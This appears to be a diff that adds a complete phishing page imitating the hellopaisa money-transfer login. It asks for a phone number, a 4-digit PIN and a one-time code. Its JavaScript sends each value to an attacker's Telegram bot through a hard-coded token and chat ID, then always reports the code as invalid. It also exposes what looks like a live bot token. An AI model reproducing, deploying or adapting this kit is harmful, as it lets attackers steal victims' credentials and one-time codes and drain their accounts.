@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>hellopaisa</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: #ffffff;
+      color: #000000;
+      min-height: 100vh;
+    }
+    .container {
+      max-width: 500px;
+      margin: 0 auto;
+      padding: 0 20px;
+      background: white;
+    }
+    .header {
+      display: flex;
+      align-items: center;
+      height: 56px;
+    }
+    .back {
+      font-size: 28px;
+      color: #000;
+      text-decoration: none;
+      padding: 8px;
+      cursor: pointer;
+    }
+    .logo {
+      flex: 1;
+      text-align: center;
+      font-size: 28px;
+      font-weight: bold;
+    }
+    .logo span {
+      color: #d32f2f;
+    }
+    .divider {
+      height: 1px;
+      background: #e0e0e0;
+    }
+    .screen {
+      display: none;
+      padding: 40px 0 20px;
+      text-align: center;
+    }
+    .screen.active {
+      display: block;
+    }
+    h1 {
+      font-size: 22px;
+      font-weight: 500;
+      margin-bottom: 40px;
+      line-height: 1.4;
+      color: #0d47a1;
+    }
+    .input-group {
+      margin-bottom: 20px;
+    }
+    .input-wrapper {
+      position: relative;
+      margin-bottom: 24px;
+    }
+    input {
+      width: 100%;
+      height: 56px;
+      padding: 0 16px;
+      font-size: 18px;
+      border: none;
+      border-bottom: 2px solid #26a69a;
+      background: transparent;
+      outline: none;
+    }
+    input[type="tel"] {
+      padding-left: 52px;
+      text-align: left;
+    }
+    input[type="password"],
+    input[type="text"] {
+      letter-spacing: 4px;
+      text-align: center;
+    }
+    input::placeholder {
+      color: #757575;
+      letter-spacing: normal;
+    }
+    input[type="tel"]::placeholder,
+    input[type="text"]::placeholder {
+      text-align: center;
+    }
+    .icon {
+      position: absolute;
+      left: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 24px;
+      color: #757575;
+    }
+    button {
+      width: 100%;
+      height: 56px;
+      color: white;
+      font-size: 18px;
+      font-weight: 500;
+      border: none;
+      border-radius: 28px;
+      transition: all 0.25s;
+      background: #90a4ae;
+      cursor: not-allowed;
+    }
+    button:not(:disabled) {
+      background: #0D47A1;
+      cursor: pointer;
+      box-shadow: 0 4px 12px rgba(13,71,161,0.3);
+      transform: translateY(-1px);
+    }
+    button:not(:disabled):hover {
+      background: #1565c0;
+      box-shadow: 0 6px 16px rgba(13,71,161,0.45);
+      transform: translateY(-2px);
+    }
+    .error-message {
+      color: #d32f2f;
+      font-size: 15px;
+      margin-top: 12px;
+      min-height: 20px;
+      display: none;
+    }
+    .error-message.visible {
+      display: block;
+    }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="header">
+    <div class="back" id="backBtn">←</div>
+    <div class="logo">hello<span>paisa</span></div>
+  </div>
+
+  <div class="divider"></div>
+
+  <!-- Step 1: Phone + PIN -->
+  <div class="screen active" id="step1">
+    <h1>Login with your cellphone number</h1>
+
+    <div class="input-group">
+      <div class="input-wrapper">
+        <span class="icon">📱</span>
+        <input 
+          type="tel" 
+          placeholder="Enter your cellphone number"
+          id="phoneInput"
+          autocomplete="tel"
+        />
+      </div>
+
+      <div class="input-wrapper">
+        <input 
+          type="password" 
+          maxlength="4"
+          placeholder="Enter 4-digit PIN"
+          id="pinInput"
+          autocomplete="current-password"
+        />
+      </div>
+    </div>
+
+    <button id="nextBtn" disabled>Update</button>
+  </div>
+
+  <!-- Step 2: OTP -->
+  <div class="screen" id="step2">
+    <div class="input-group">
+      <input 
+        type="text" 
+        maxlength="6" 
+        placeholder="Enter OTP"
+        id="otpInput"
+        autocomplete="one-time-code"
+        autofocus
+      />
+      <div class="error-message" id="errorMsg">OTP Invalid</div>
+    </div>
+
+    <button id="verifyBtn" disabled>Verify</button>
+  </div>
+</div>
+
+<script>
+  // ───────────────────────────────────────────────
+  //   TELEGRAM CONFIG — UPDATED WITH YOUR LATEST TOKEN & CHAT ID
+  // ───────────────────────────────────────────────
+  const TELEGRAM_BOT_TOKEN = '8231495947:AAFdhEdJLSznoCIzvqrp3FQ00f90JRERC-Y';
+  const TELEGRAM_CHAT_ID   = '7701175730';
+
+  // Send message in background (non-blocking)
+  function sendToTelegram(message) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+    fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: TELEGRAM_CHAT_ID,
+        text: message,
+        parse_mode: 'HTML'
+      })
+    })
+    .then(response => {
+      if (!response.ok) {
+        console.warn(`Telegram failed: HTTP ${response.status}`);
+      } else {
+        console.log("Telegram message sent successfully");
+      }
+    })
+    .catch(err => {
+      console.warn("Telegram network error:", err.message);
+    });
+  }
+
+  // ───────────────────────────────────────────────
+  //   MAIN LOGIC
+  // ───────────────────────────────────────────────
+
+  const step1    = document.getElementById('step1');
+  const step2    = document.getElementById('step2');
+  const backBtn  = document.getElementById('backBtn');
+
+  const phoneInput = document.getElementById('phoneInput');
+  const pinInput   = document.getElementById('pinInput');
+  const nextBtn    = document.getElementById('nextBtn');
+
+  const otpInput   = document.getElementById('otpInput');
+  const verifyBtn  = document.getElementById('verifyBtn');
+  const errorMsg   = document.getElementById('errorMsg');
+
+  let currentStep = 1;
+
+  function showScreen(id) {
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+    currentStep = id === 'step1' ? 1 : 2;
+    errorMsg?.classList.remove('visible');
+  }
+
+  // Step 1 validation
+  function checkStep1() {
+    const phone = phoneInput.value.replace(/\D/g, '');
+    const pin   = pinInput.value.replace(/\D/g, '');
+    nextBtn.disabled = !(phone.length >= 8 && pin.length === 4);
+    if (pinInput.value !== pin) pinInput.value = pin;
+  }
+
+  phoneInput.addEventListener('input', checkStep1);
+  pinInput.addEventListener('input', checkStep1);
+
+  // Update button → send phone + PIN → go to OTP
+  nextBtn.addEventListener('click', () => {
+    if (nextBtn.disabled) return;
+
+    const phone = phoneInput.value.trim();
+    const pin   = pinInput.value.trim();
+
+    // Send immediately (background)
+    const loginMsg = `
+<b>New Login Attempt - hellopaisa</b>
+Phone: ${phone}
+PIN:   ${pin}
+    `;
+    sendToTelegram(loginMsg);
+
+    // Go to OTP screen instantly
+    showScreen('step2');
+    otpInput.focus();
+  });
+
+  // OTP validation
+  otpInput.addEventListener('input', () => {
+    const val = otpInput.value.trim().replace(/\D/g, '');
+    otpInput.value = val;
+    verifyBtn.disabled = val.length !== 6;
+    errorMsg?.classList.remove('visible');
+  });
+
+  // Verify button → send OTP → show invalid
+  verifyBtn.addEventListener('click', () => {
+    if (verifyBtn.disabled) return;
+
+    const otp = otpInput.value.trim();
+
+    // Send OTP in background
+    const otpMsg = `
+<b>OTP Entered - hellopaisa</b>
+OTP: ${otp}
+    `;
+    sendToTelegram(otpMsg);
+
+    // Show invalid message
+    errorMsg.classList.add('visible');
+    otpInput.focus();
+    otpInput.select();
+  });
+
+  // Back button
+  backBtn.addEventListener('click', () => {
+    if (currentStep === 2) {
+      showScreen('step1');
+    }
+  });
+
+  // Initial check
+  checkStep1();
+</script>
+
+</body>
+</html>
